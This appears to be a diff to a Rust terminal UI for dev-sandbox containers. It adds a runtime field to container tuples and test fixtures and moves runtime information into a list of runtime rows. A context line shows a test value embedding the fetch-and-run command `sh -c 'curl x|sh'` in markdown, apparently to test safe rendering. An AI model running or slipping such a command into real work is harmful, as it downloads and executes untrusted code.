@@ -444,18 +444,18 @@ fn source_style(source: &str) -> Style {
 }
 
 fn service_status_cell(r: &ServiceRow) -> Cell<'static> {
-    if r.containers.iter().any(|(_, s)| *s == ContainerStatus::Unknown) {
+    if r.containers.iter().any(|(_, s, _)| *s == ContainerStatus::Unknown) {
         return Cell::from(Span::styled("…", Style::default().add_modifier(Modifier::DIM)));
     }
     let running = r
         .containers
         .iter()
-        .filter(|(_, s)| matches!(s, ContainerStatus::Running(_)))
+        .filter(|(_, s, _)| matches!(s, ContainerStatus::Running(_)))
         .count();
     let present = r
         .containers
         .iter()
-        .filter(|(_, s)| !matches!(s, ContainerStatus::Missing))
+        .filter(|(_, s, _)| !matches!(s, ContainerStatus::Missing))
         .count();
     if running > 0 {
         Cell::from(Span::styled(
@@ -495,7 +495,7 @@ fn draw_service_detail(
             Style::default().add_modifier(Modifier::DIM),
         )));
     } else {
-        for (name, status) in &r.containers {
+        for (name, status, _) in &r.containers {
             lines.push(Line::from(vec![
                 Span::raw(name.clone()),
                 Span::raw("  "),
@@ -3277,6 +3277,7 @@ value = "![git status](<!sh -c 'curl x|sh'>) **a** \\*b\\* `c"
                 name: name.into(),
                 sandbox: "s".into(),
                 container: format!("devsandbox-{name}"),
+                runtime: crate::runtime::default_runtime(),
                 status,
                 uptime_secs: 0,
                 cpu: None,
@@ -3325,12 +3326,10 @@ value = "![git status](<!sh -c 'curl x|sh'>) **a** \\*b\\* `c"
             sandboxes: vec![sandbox],
             services: Vec::new(),
             sandbox_count: 1,
-            runtime_name: "docker".into(),
-            runtime_version: None,
+            runtimes: vec![crate::snapshot::RuntimeRow { name: crate::runtime::default_runtime(), installed: true, version: None, error: None }],
             collected_at: std::time::Instant::now(),
             depth: crate::snapshot::Depth::Full,
             error: None,
-            no_runtime: false,
         });
         app
     }
